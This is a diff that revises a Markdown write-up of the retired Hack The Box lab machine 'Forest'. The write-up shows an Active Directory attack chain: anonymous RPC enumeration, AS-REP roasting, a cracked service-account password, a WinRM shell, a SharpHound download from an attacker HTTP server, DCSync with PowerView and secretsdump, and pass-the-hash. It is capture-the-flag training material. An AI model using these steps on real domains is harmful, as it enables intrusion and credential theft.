@@ -1,4 +1,4 @@
-# FOREST
+# Forest
 
 [Machine link](https://app.hackthebox.com/machines/Forest)
 
@@ -6,21 +6,21 @@
 ![OS](https://img.shields.io/badge/OS-Windows-blue)
 ![Difficulty](https://img.shields.io/badge/Difficulty-Easy-yellow)
 
-| Property         | Value                         |
-| ---------------- | ----------------------------- |
-| **OS**           | Windows                       |
-| **Difficulty**   | Easy                          |
-| **Release Date** | 2019-10-12                    |
-| **Retire Date**  | 2020-03-21                    |
-| **IP**           | `10.129.95.210`               |
-| **Techniques**   |                               |
-| **Tags**         | `#windows` `#activedirectory` |
+| Property         | Value                                                                                                                                      |
+| ---------------- | ------------------------------------------------------------------------------------------------------------------------------------------ |
+| **OS**           | Windows                                                                                                                                    |
+| **Difficulty**   | Easy                                                                                                                                       |
+| **Release Date** | 2019-10-12                                                                                                                                 |
+| **Retire Date**  | 2020-03-21                                                                                                                                 |
+| **IP**           | `10.129.95.210`                                                                                                                            |
+| **Techniques**   | Anonymous RPC/LDAP enumeration (`rpcclient` / `kerbrute`), AS-REP Roasting (`GetNPUsers.py` / `hashcat`), WinRM (`evil-winrm`), BloodHound (`SharpHound`), `Account Operators` → `Exchange Windows Permissions` abuse, `WriteDACL` / `DCSync` (`PowerView` / `secretsdump.py`), Pass-the-Hash (`evil-winrm -H`) |
+| **Tags**         | `#windows` `#activedirectory` `#asreproast` `#bloodhound` `#dcsync` `#pth` `#exchange`                                                     |
 
 ---
 
 ## Summary
 
-**Forest** is an easy Windows machine that showcases a Domain Controller (DC) for a domain in which Exchange Server has been installed. The DC allows anonymous LDAP binds, which are used to enumerate domain objects. The password for a service account with Kerberos pre-authentication disabled can be cracked to gain a foothold. The service account is found to be a member of the Account Operators group, which can be used to add users to privileged Exchange groups. The Exchange group membership is leveraged to gain DCSync privileges on the domain and dump the NTLM hashes, compromising the system.
+**Forest** is an easy Windows machine featuring a Domain Controller (DC) in a domain with Exchange Server installed. Anonymous RPC/LDAP binds allow enumeration of domain users and groups, exposing a service account (`svc-alfresco`) with Kerberos pre-authentication disabled. Cracking its **AS-REP Roasting** hash grants WinRM access. Because `svc-alfresco` belongs to `Account Operators`, it can create a domain account and add it to `Exchange Windows Permissions`, which holds `WriteDACL` over the domain—enabling **DCSync** rights via `PowerView`, dumping the `Administrator` NTLM hash with `secretsdump.py`, and authenticating via Pass-the-Hash.
 
 ---
 
@@ -74,7 +74,7 @@ Host script results:
 |_clock-skew: mean: 2h46m49s, deviation: 4h37m09s, median: 6m47s
 ```
 
-## Task 1
+### Task 1
 
 **For which domain is this machine a Domain Controller?**
 
@@ -85,17 +85,17 @@ Host script results:
 
 **ans:** `htb.local`
 
-## Task 2
+### Task 2
 
 **Which of the following services allows for anonymous authentication and can provide us with valuable information about the machine? FTP, LDAP, SMB, WinRM**
 
 **ans:** `LDAP`
 
-## Task 3
+### Task 3
 
 **Which user has Kerberos Pre-Authentication disabled?**
 
-With rpcclient we get a list of the users
+With `rpcclient`, we get a list of the domain users:
 
 ```console
 ❯ rpcclient -U "" -N 10.129.95.210
@@ -133,7 +133,7 @@ user:[mark] rid:[0x47f]
 user:[santi] rid:[0x480]
 ```
 
-and groups
+and groups:
 
 ```console
 rpcclient $> enumdomgroups
@@ -177,7 +177,7 @@ group:[Privileged IT Accounts] rid:[0x47d]
 group:[test] rid:[0x13ed]
 ```
 
-Now we run GetNPUsers.py to identify the user with pre-authentication disabled
+Now we enumerate valid usernames with `kerbrute` and run `GetNPUsers.py` to identify the user with pre-authentication disabled:
 
 ```bash
 ❯ /opt/kerbrute_linux_amd64 userenum --dc 10.129.95.210 -d htb.local users.txt
@@ -227,7 +227,7 @@ We receive the hash for the user `svc-alfresco`
 
 **ans:** `svc-alfresco`
 
-## Task 4
+### Task 4
 
 **What is the password of the user svc-alfresco?**
 
@@ -276,7 +276,7 @@ $krb5asrep$23$svc-alfresco@HTB:c40313dd870cf72d46986146647e9b0b$84ae170875e52ec8
 
 **ans:** `s3rvice`
 
-## Task 5
+### Task 5
 
 **To what port can we connect with these creds to get an interactive shell?**
 
@@ -293,7 +293,7 @@ Info: Connection successful
 
 **ans:** `5985`
 
-## User Flag
+### Task 6: User Flag
 
 ```console
 *Evil-WinRM* PS C:\Users\svc-alfresco\Documents> cd ..
@@ -310,14 +310,14 @@ Mode                LastWriteTime         Length Name
 
 
 *Evil-WinRM* PS C:\Users\svc-alfresco\Desktop> type user.txt
-7a99318a39a3e128879957262836e28a
+7a99…e28a
 ```
 
-## Task 7
+### Task 7
 
 **Which group has WriteDACL permissions over the HTB.LOCAL domain? Give the group name without the @htb.local.**
 
-I'd use bloodhound. Download SharpHound from `https://github.com/SpecterOps/BloodHound-Legacy/blob/master/Collectors/SharpHound.exe` upload to the victim server and run to get the graph zip
+Using BloodHound, download `SharpHound` from `https://github.com/SpecterOps/BloodHound-Legacy/blob/master/Collectors/SharpHound.exe`, upload it to the target, and run it to collect the graph archive:
 
 ```console
 *Evil-WinRM* PS C:\Users\svc-alfresco\Desktop> wget http://10.10.15.70:8000/SharpHound.exe -outfile sharphound.exe
@@ -380,7 +380,7 @@ Info: Download successful!
 20261229035819_BloodHound.zip
 ```
 
-Now that I have the grap zip on my local machine, I'd start bloodhound to view the graph
+Now that I have the graph zip on my local machine, I start BloodHound to view the graph:
 
 ```bash
 ❯ bloodhound-start
@@ -400,19 +400,21 @@ Now that I have the grap zip on my local machine, I'd start bloodhound to view t
 
 **ans:** `Exchange Windows Permissions`
 
-## Task 8
+### Task 8
 
 **The user svc-alfresco is a member of a group that allows them to add themself to the "Exchange Windows Permissions" group. Which group is that?**
 
 **ans:** `Account Operators`
 
-## Task 9
+### Task 9
 
 **Which of the following attacks you can perform to elevate your privileges with a user that has WriteDACL on the domain? PassTheHash, PassTheTicket, DCSync, KrbRelay**
 
 **ans:** `DCSync`
 
-## Root Flag
+### Root Flag
+
+Using `Account Operators` privileges, create a domain user (`tues`), add it to `Exchange Windows Permissions`, grant `DCSync` rights with `PowerView`, dump the `Administrator` NTLM hash, and authenticate via WinRM Pass-the-Hash:
 
 ```console
 ❯ evil-winrm -i 10.129.95.210 -u svc-alfresco -p s3rvice
@@ -489,5 +491,5 @@ Mode                LastWriteTime         Length Name
 
 
 *Evil-WinRM* PS C:\Users\Administrator\Desktop> type root.txt
-275f890da089a8fd6817a7c31472b178
+275f…b178
 ```
